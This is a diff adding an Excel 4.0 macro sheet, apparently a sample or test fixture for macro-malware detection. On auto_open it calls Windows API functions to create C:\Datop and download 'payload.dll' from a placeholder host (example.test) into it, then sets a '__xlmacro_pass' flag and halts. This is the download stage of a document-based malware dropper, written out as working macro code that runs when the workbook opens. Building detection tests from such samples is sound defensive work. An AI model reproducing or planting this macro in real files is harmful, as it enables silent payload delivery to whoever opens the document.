@@ -1,0 +1,12 @@
+sheet XLM_CALL
+auto_open A1
+
+A1 =CALL("Kernel32","CreateDirectoryA","JCJ","C:\Datop",0)
+A2 =SET.NAME("module","URLMON")
+A3 =SET.NAME("proc","URLDownloadToFileA")
+A4 =SET.NAME("sig","JJCCJJ")
+A5 =SET.NAME("url","https://example.test/payload.dll")
+A6 =SET.NAME("path","C:\Datop\payload.dll")
+A7 =CALL(module,proc,sig,0,url,path,0,0)
+A8 =SET.NAME("__xlmacro_pass",TRUE)
+A9 =HALT()
